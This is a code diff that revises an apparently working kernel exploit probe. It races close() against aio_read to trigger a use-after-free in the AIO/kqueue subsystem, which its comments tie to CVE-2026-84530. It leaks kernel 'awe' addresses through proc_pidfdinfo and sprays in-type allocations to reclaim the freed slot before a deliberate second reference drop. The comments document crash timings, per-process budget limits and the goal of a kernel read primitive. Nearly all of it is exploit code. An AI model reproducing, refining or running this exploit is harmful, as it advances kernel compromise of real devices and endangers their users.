@@ -53,7 +53,7 @@
 
 extern int proc_pidfdinfo(int pid, int fd, int flavor, void *buffer, int buffersize);
 
-#define P205_BUILD @"p205-aio-intype-reclaim-sdata-v1"
+#define P205_BUILD @"p205-awe-in-type-reclaim-v2-knoteoracle"
 
 struct p205_kevent_qos {
     uint64_t ident;
@@ -161,7 +161,15 @@ static void p205_reap_safe(struct aiocb *cb, int fd) {
 static volatile int g_p205_closer_go = 0;
 static volatile int g_p205_closer_done = 0;
 static volatile int g_p205_closer_stop = 0;
-static volatile int g_p205_target_fd = -1;
+static volatile int32_t g_p205_target_fd = -1;
+
+/* Atomic claim of the target fd value: winner (main or closer) gets the fd to close, loser gets -1.
+ * Eliminates any double-close of a recycled fd number (v1 hazard). */
+static int p205_claim_target_fd(int fd) {
+    int32_t expected = (int32_t)fd;
+    if (__sync_bool_compare_and_swap(&g_p205_target_fd, expected, -1)) return fd;
+    return -1;
+}
 
 static void *p205_closer_fn(void *unused) {
     (void)unused;
@@ -169,12 +177,12 @@ static void *p205_closer_fn(void *unused) {
     for (;;) {
         if (g_p205_closer_stop) return NULL;
         if (g_p205_closer_go) {
-            int fd = g_p205_target_fd;
+            int fd = p205_claim_target_fd(g_p205_target_fd);
             if (fd >= 0) {
                 close(fd);
-                g_p205_closer_go = 0;
                 __sync_add_and_fetch(&g_p205_closer_done, 1);
             }
+            __sync_lock_test_and_set(&g_p205_closer_go, 0);
         }
     }
 }
@@ -250,10 +258,22 @@ static void *p205_closer_fn(void *unused) {
     }
     s_ranOnce = YES;
 
-    /* ---- S1: race -> (EAGAIN) -> in-type `awe` spray BEFORE close(keep) -> overlap test -> second put ---- */
-    p205_pin(7);
-    pthread_t closer;
+    /* ---- S1 v2: faithful `aio-uaf-v5b` trigger cadence (proven 26.5 panic at it=45 close(keep), 21:48:04)
+     * with the 84530 `sdata` oracle on `keep` right before EVERY close(keep), and a small budget-safe
+     * in-type `awe` reclaim probe ONLY when `keep` actually holds knotes.
+     *
+     * Why v1 died on round 0 (verified on 23F77 binary + device log):
+     *   - Per-process active AIO budget (`proc+0x47c` vs limit at 0xfffffff00a890720) is 8.
+     *   - v1 sprayed 64 back-to-back `aio_read`s in one tight loop -> 6 filled budget and 58 failed
+     *     transient EAGAIN; then v1 reaped spray and closed `keep` which had 0 knotes -> no-op put, stop.
+     *   - `aio-uaf-v5b` never sprayed 64 `awe`s: it ran occupant+racer `EAGAIN` 46 times in a row with
+     *     churn between race and close(keep), accumulating the dangling-knote/freed-`awe` condition.
+     *   - `sdata` in PROC_PIDFDKQUEUE_EXTINFO is `kn_sdata` = `entryp` (`awe` kernel address, CVE-2026-84530
+     *     live on 23F77). It persists in `kn_sdata` while the knote is attached even after `awe` free —
+     *     so pre-close `sdata` on `keep` is the exact address list of `awe` slots `close(keep)` will touch. */
+
     g_p205_closer_stop = 0;
+    pthread_t closer;
     if (pthread_create(&closer, NULL, p205_closer_fn, NULL) != 0) {
         p205_log(@"STOP closer thread create failed");
         close(file); free(wbuf); free(rbuf); if (lfd >= 0) close(lfd);
@@ -261,19 +281,26 @@ static void *p205_closer_fn(void *unused) {
     }
 
     struct aiocb *occ = calloc(1, sizeof(struct aiocb));
-    
-    int rounds = 24;
-    int hitsEAGAIN = 0, overlapRounds = 0;
+    int rounds = 120;
+    int eagainHits = 0, roundsWithKeepAtClose = 0, overlapEvents = 0, occFails = 0, otherRc = 0;
     BOOL stopClean = NO;
+    uint64_t allKeepSd[32]; int nAllKeepSd = 0;
+    (void)allKeepSd; (void)nAllKeepSd;
 
     for (int r = 0; r < rounds && !stopClean; r++) {
-        if ([fm fileExistsAtPath:killPath]) { p205_log([NSString stringWithFormat:@"[S1] p205_noarm.txt created mid-run at round %d — clean stop.", r]); break; }
-
-        /* Occupant entry on the same file, then REUSE `occ` for the kevent race (proven 84530 recipe). */
-        p205_fill_file_cb(occ, file, rbuf, 4096, SIGEV_NONE, 0, 0);
-        if (p205_do_aio_read(occ) != 0) {
-            p205_log([NSString stringWithFormat:@"[r%d] occupant aio_read failed errno=%d (AIO budget consumed by leaks?) — clean stop", r, errno]);
+        if (r > 0 && [fm fileExistsAtPath:killPath]) {
+            p205_log([NSString stringWithFormat:@"[S1] p205_noarm.txt created mid-run at round %d — clean stop.", r]);
             stopClean = YES; break;
+        }
+
+        /* 1. Occupant SIGEV_NONE aio_read on `occ` (identical to v4_fill_none). */
+        p205_fill_file_cb(occ, file, rbuf, 1, SIGEV_NONE, 0, 0);
+        if (p205_do_aio_read(occ) != 0) {
+            occFails++;
+            p205_reap_safe(occ, file);
+            if (occFails % 16 == 1) p205_log([NSString stringWithFormat:@"[r%d] occupant aio_read failed errno=%d (occFails=%d)", r, errno, occFails]);
+            usleep(2000);
+            continue;
         }
 
         int kq = kqueue();
@@ -281,129 +308,137 @@ static void *p205_closer_fn(void *unused) {
         int keep = dup(kq);
         if (keep < 0) { close(kq); p205_reap_safe(occ, file); continue; }
 
+        /* 2. Race: CAS-claimable target fd so only ONE thread ever calls close(kq). */
         g_p205_closer_go = 0;
         g_p205_closer_done = 0;
-        g_p205_target_fd = kq;
+        __sync_lock_test_and_set(&g_p205_target_fd, (int32_t)kq);
         __sync_synchronize();
-        g_p205_closer_go = 1;
-        /* no sleep here: concurrent close races aio_read; sleeping made close finish first -> EBADF(9) instead of EAGAIN(35) (v1 receipt) */
+        __sync_lock_test_and_set(&g_p205_closer_go, 1);
+
         p205_fill_file_cb(occ, file, rbuf, 1, SIGEV_KEVENT, kq, 0xD205A1000000ULL | (uint64_t)r);
         int rc = p205_do_aio_read(occ);
         int saved = errno;
-        g_p205_closer_go = 0;
-        for (int s = 0; s < 1000 && g_p205_closer_done == 0; s++) usleep(100);
-        if (g_p205_closer_done == 0 && g_p205_target_fd == kq) {
-            g_p205_target_fd = -1;
-            close(kq);
-        }
 
-        uint64_t oldSd[64], oldUd[64];
-        int nOld = p205_harvest_sdata(keep, oldSd, oldUd, 64, NULL);
-        p205_log([NSString stringWithFormat:@"[r%d] race rc=%d err=%d knotesWithSdataOnKeep=%d %@%@",
-                  r, rc, saved, nOld,
-                  nOld > 0 ? @"sdata first=0x" : @"sdata=none",
-                  nOld > 0 ? [NSString stringWithFormat:@"%llx", (unsigned long long)oldSd[0]] : @""]);
+        __sync_lock_test_and_set(&g_p205_closer_go, 0);
+        /* Give a claimed closer a brief moment to finish its close() before we reuse anything. */
+        for (int s = 0; s < 500 && g_p205_closer_done == 0; s++) usleep(20);
+        int mine = p205_claim_target_fd(kq);
+        if (mine >= 0) close(mine);   /* main closes only if closer did not claim it */
+
+        uint64_t postSd[64], postUd[64];
+        int nPost = p205_harvest_sdata(keep, postSd, postUd, 64, NULL);
+        if (rc == 0) otherRc++; else if (saved != EAGAIN) otherRc++;
+
+        /* 3. Reap occupant (`aio_error != EINPROGRESS` before `aio_return` so never blocks). */
+        p205_reap_safe(occ, file);
 
         if (!(rc != 0 && saved == EAGAIN)) {
-            p205_reap_safe(occ, file);
             close(keep);
+            if (r < 12 || r % 16 == 0 || nPost > 0)
+                p205_log([NSString stringWithFormat:@"[r%d] non-EAGAIN race rc=%d err=%d postRaceKeepSdata=%d (otherRc so far=%d)", r, rc, saved, nPost, otherRc]);
             continue;
         }
-        hitsEAGAIN++;
 
-        /* FIRST PUT (or failed-request cleanup) has run. `keep` still holds any surviving knote state on the kqueue.
-         * IN-TYPE RECLAIM: fresh `awe` allocations via aio_read (the ONLY allocations that can claim a freed `awe` slot),
-         * tagged per spray kqueue, kept LIVE (not reaped) while we check overlap. */
-        enum { SPRAY = 64, SKQ = 16 };
-        int skq[SKQ];
-        for (int i = 0; i < SKQ; i++) skq[i] = kqueue();
-        struct aiocb *scb = calloc(SPRAY, sizeof(struct aiocb));
-        int sprayOk = 0, sprayFailErr = 0;
-        for (int i = 0; i < SPRAY; i++) {
-            int kqi = skq[i % SKQ];
-            if (kqi < 0) continue;
-            uint64_t tag = 0xD205B2000000ULL | ((uint64_t)r << 16) | (uint64_t)i;
-            p205_fill_file_cb(&scb[i], file, (uint8_t *)rbuf + (i % 16) * 16, 16, SIGEV_KEVENT, kqi, tag);
-            int src = p205_do_aio_read(&scb[i]);
-            if (src == 0) sprayOk++;
-            else sprayFailErr = errno;
+        eagainHits++;
+
+        /* 4. Proven inter-phase churn window (v5 lineage ran VT + APFS churn + witness here before close(keep)). */
+        char cp[512];
+        for (int i = 0; i < 16; i++) {
+            snprintf(cp, sizeof cp, "%s/.p205_churn_%d_%d", docs.fileSystemRepresentation, (int)getpid(), i);
+            int cfd = open(cp, O_CREAT | O_RDWR | O_TRUNC, 0600);
+            if (cfd >= 0) { ssize_t w = write(cfd, "x", 1); (void)w; close(cfd); }
+            unlink(cp);
         }
-        usleep(1000);   /* let fast regular-file reads settle */
-        uint64_t newSd[256], newUd[256];
-        int totalNew = 0;
-        for (int i = 0; i < SKQ; i++) {
-            uint64_t tSd[64], tUd[64];
-            int nn = p205_harvest_sdata(skq[i], tSd, tUd, 64, NULL);
-            for (int j = 0; j < nn && totalNew < 256; j++) { newSd[totalNew] = tSd[j]; newUd[totalNew] = tUd[j]; totalNew++; }
+        /* Small budget-clean in-type zone churn (SIGEV_NONE + safe reap -> frees its own awe via aio_return). */
+        for (int i = 0; i < 2; i++) {
+            struct aiocb cbz;
+            p205_fill_file_cb(&cbz, file, rbuf, 8, SIGEV_NONE, 0, 0);
+            if (p205_do_aio_read(&cbz) == 0) p205_reap_safe(&cbz, file);
+        }
+        usleep(15000);
+
+        /* 5. Harvest `keep` sdata RIGHT BEFORE the second put (close(keep)). */
+        uint64_t preSd[64], preUd[64];
+        int nPre = p205_harvest_sdata(keep, preSd, preUd, 64, NULL);
+        if (nPre > 0) {
+            roundsWithKeepAtClose++;
+            p205_log([NSString stringWithFormat:@"[r%d] PRE-2ND-PUT keep=%d knotesWithSdata=%d (postRace=%d, eagainHits=%d):", r, keep, nPre, nPost, eagainHits]);
+            for (int i = 0; i < nPre && i < 8; i++)
+                p205_log([NSString stringWithFormat:@"    keep[%d] udata=0x%llx sdata(awe)=0x%llx", i, (unsigned long long)preUd[i], (unsigned long long)preSd[i]]);
+        } else if (r < 8 || r % 16 == 0) {
+            p205_log([NSString stringWithFormat:@"[r%d] EAGAIN window HIT — pre-close keepSdata=0 (close(keep) has no knote target). eagainHits=%d", r, eagainHits]);
         }
 
-        /* Overlap: identical sdata appearing on `keep` knotes AND on spray knotes. */
-        int overlaps = 0;
-        uint64_t ovVal[16]; uint64_t ovTag[16];
-        for (int a = 0; a < nOld; a++) {
-            for (int b = 0; b < totalNew; b++) {
-                if (oldSd[a] == newSd[b]) {
-                    int dup = 0;
-                    for (int k = 0; k < overlaps; k++) if (ovVal[k] == oldSd[a]) dup = 1;
-                    if (!dup && overlaps < 16) { ovVal[overlaps] = oldSd[a]; ovTag[overlaps] = newUd[b]; overlaps++; }
+        /* 6. Budget-safe in-type reclaim probe ONLY when `keep` holds knotes (<=4 fresh `awe`s, never 64). */
+        if (nPre > 0) {
+            enum { VSPRAY = 4 };
+            int vskq[VSPRAY];
+            for (int i = 0; i < VSPRAY; i++) vskq[i] = kqueue();
+            struct aiocb vcb[VSPRAY];
+            int vOk = 0, vFailErr = 0;
+            for (int i = 0; i < VSPRAY; i++) {
+                if (vskq[i] < 0) continue;
+                p205_fill_file_cb(&vcb[i], file, rbuf, 8, SIGEV_KEVENT, vskq[i], 0xD205B2000000ULL | ((uint64_t)r << 8) | (uint64_t)i);
+                if (p205_do_aio_read(&vcb[i]) == 0) vOk++;
+                else vFailErr = errno;
+            }
+            usleep(20000);
+            uint64_t newSd[16], newUd[16];
+            int nNew = 0;
+            for (int i = 0; i < VSPRAY; i++) {
+                uint64_t tS[8], tU[8];
+                int nn = p205_harvest_sdata(vskq[i], tS, tU, 8, NULL);
+                for (int j = 0; j < nn && nNew < 16; j++) { newSd[nNew] = tS[j]; newUd[nNew] = tU[j]; nNew++; }
+            }
+            int overlaps = 0;
+            uint64_t ovVal[16], ovTag[16];
+            for (int i = 0; i < nPre; i++) {
+                for (int j = 0; j < nNew; j++) {
+                    if (preSd[i] == newSd[j]) {
+                        int dupf = 0;
+                        for (int k = 0; k < overlaps; k++) if (ovVal[k] == preSd[i]) dupf = 1;
+                        if (!dupf && overlaps < 16) { ovVal[overlaps] = preSd[i]; ovTag[overlaps] = newUd[j]; overlaps++; }
+                    }
                 }
             }
-        }
-        /* Also measure how many keep sdata values match ANY spray sdata (same as overlaps) + count old unique */
-        p205_log([NSString stringWithFormat:@"[r%d-intype] spray submitted ok=%d/64 failErr=%d, unique spray sdata=%d, keep sdata=%d, OVERLAP=%d",
-                  r, sprayOk, sprayFailErr, totalNew, nOld, overlaps]);
-        for (int k = 0; k < overlaps; k++) {
-            p205_log([NSString stringWithFormat:@"  OVERLAP sdata=0x%llx (new spray knote udata=0x%llx)",
-                      (unsigned long long)ovVal[k], (unsigned long long)ovTag[k]]);
+            p205_log([NSString stringWithFormat:@"  [r%d-intype] <=4 spray ok=%d failErr=%d spraySdata=%d OVERLAP=%d", r, vOk, vFailErr, nNew, overlaps]);
+            for (int k = 0; k < overlaps; k++)
+                p205_log([NSString stringWithFormat:@"  OVERLAP awe=0x%llx sprayKnoteUdata=0x%llx", (unsigned long long)ovVal[k], (unsigned long long)ovTag[k]]);
+
+            if (overlaps > 0) {
+                overlapEvents++;
+                p205_log([NSString stringWithFormat:@"[r%d] SECOND PUT close(keep=%d) WITH OVERLAP — dropping 1 ref on aliased awe slot. Leaving spray kqueues untouched.", r, keep]);
+                close(keep); keep = -1;
+                /* Clean up only non-overlapping spray entries' budget? Do NOT touch spray kqueues — leave to force-quit. */
+                for (int i = 0; i < VSPRAY; i++) vskq[i] = -1;   /* intentionally leaked until force-quit */
+                p205_log([NSString stringWithFormat:@"[r%d] SURVIVED overlap close(keep) — primitive receipt logged, clean stop to preserve process.", r]);
+                stopClean = YES;
+                break;
+            }
+
+            /* No overlap: reap vcb where not in progress, close spray kqueues, then close(keep) as 2nd put. */
+            for (int i = 0; i < VSPRAY; i++) {
+                int e = aio_error(&vcb[i]);
+                if (e != EINPROGRESS) (void)aio_return(&vcb[i]);
+                if (vskq[i] >= 0) close(vskq[i]);
+            }
         }
 
-        if (overlaps > 0) {
-            overlapRounds++;
-            /* Re-read `keep` right before the second put so the exact target addresses are on disk. */
-            uint64_t preSd[64], preUd[64];
-            int nPre = p205_harvest_sdata(keep, preSd, preUd, 64, NULL);
-            for (int i = 0; i < nPre && i < 8; i++)
-                p205_log([NSString stringWithFormat:@"  PRE-SECOND-PUT keep[%d] udata=0x%llx sdata=0x%llx", i, (unsigned long long)preUd[i], (unsigned long long)preSd[i]]);
-            p205_log([NSString stringWithFormat:@"[r%d] SECOND PUT: close(keep=%d) NOW after in-type reclaim overlap (refcount expected 1 on reclaimed slot -> clean 1->0, NOT underflow)", r, keep]);
-            close(keep); keep = -1;
-            p205_log([NSString stringWithFormat:@"[r%d] SURVIVED close(keep) — slot freed under overlap. hasKread=NO. Stopping cleanly to preserve process (force-quit after reading).", r]);
-            /* Deliberately leave spray kqueues and scb structs alone: closing them would release
-             * knote refs on the just-freed slot (uncontrolled extra release). Leak until force-quit. */
-            stopClean = YES;
-            break;
-        }
-
-        /* No overlap: log keep sdata right before close(keep) so a panic's `rc` can be matched to a logged sdata. */
-        for (int i = 0; i < nOld && i < 4; i++)
-            p205_log([NSString stringWithFormat:@"  pre-close r%d keep sdata[%d]=0x%llx", r, i, (unsigned long long)oldSd[i]]);
-        /* Reap spray requests BEFORE closing keep so spray allocations do not hold budget (releases their refs on spray awes). */
-        int reaped = 0;
-        for (int i = 0; i < SPRAY; i++) {
-            int e = aio_error(&scb[i]);
-            if (e != EINPROGRESS && e != EINVAL) { if (aio_return(&scb[i]) >= 0) reaped++; }
-        }
-        for (int i = 0; i < SKQ; i++) if (skq[i] >= 0) close(skq[i]);
-        free(scb);
-        (void)reaped;
-
-        p205_reap_safe(occ, file);
-        p205_log([NSString stringWithFormat:@"  closing keep=%d (2nd put, un-overlapped round) — next line proves survival", keep]);
+        /* 7. The second put itself. */
         close(keep); keep = -1;
-        p205_log([NSString stringWithFormat:@"  SURVIVED close(keep) r%d (EAGAIN count so far=%d)", r, hitsEAGAIN]);
-
-        if (sprayOk < 4 || sprayFailErr == EAGAIN) {
-            p205_log([NSString stringWithFormat:@"[r%d] spray ok only %d (failErr=%d) -> per-process AIO budget exhausted by leaked race entries; stopping before panic-prone dead rounds. Force-quit to release leaked fds.", r, sprayOk, sprayFailErr]);
-            stopClean = YES;
-        }
+        if (nPre > 0)
+            p205_log([NSString stringWithFormat:@"  SURVIVED close(keep) r%d after %d pre-close knotes (SURVIVED with dangling/reclaimed target — keep going).", r, nPre]);
     }
 
     g_p205_closer_stop = 1;
-    if (pthread_join(closer, NULL) != 0) { /* detached fallback not needed */ }
-    p205_log([NSString stringWithFormat:@"=== p205 SUMMARY: eagainRounds=%d overlapRounds=%d cleanStop=%d ===", hitsEAGAIN, overlapRounds, stopClean]);
-    if (overlapRounds == 0) {
-        p205_log(@"NO OVERLAP observed this tap. If logs show 'keep sdata' non-zero before close and zero after, that proves knotes on keep STILL reference their sdata across close-free (slot reuse under old knote). If keep sdata is 0 from r0, then the EAGAIN path leaves NO knote on keep's kqueue — meaning the double-release lives inside the failed aio_read + reap path instead, and next probe must tag with close-order.");
+    __sync_lock_test_and_set(&g_p205_closer_go, 0);
+    pthread_join(closer, NULL);
+
+    p205_log([NSString stringWithFormat:@"=== p205 v2 SUMMARY: roundsWithEAGAIN=%d roundsWithKeepKnotesBeforeClose=%d overlapEvents=%d otherRaceRc=%d occFails=%d cleanStop=%d ===",
+              eagainHits, roundsWithKeepAtClose, overlapEvents, otherRc, occFails, (int)stopClean]);
+    if (roundsWithKeepAtClose == 0) {
+        p205_log(@"No pre-close knotes on `keep` in any EAGAIN round: the race's EAGAIN cleanup detached its knote. Next step (if unpanicked): check `p84530_aio_kqueue_log.txt` and v5b's exact VT-churn timing (1 s/iter).");
     }
-    p205_log(@"hasKread=NO (gate stays kread32(kbase)==0xfeedfacf). Log saved to p205_aio_log.txt; sidecar notes only in this log.");
     close(file);
     free(wbuf); free(rbuf); free(occ);
     if (lfd >= 0) close(lfd);
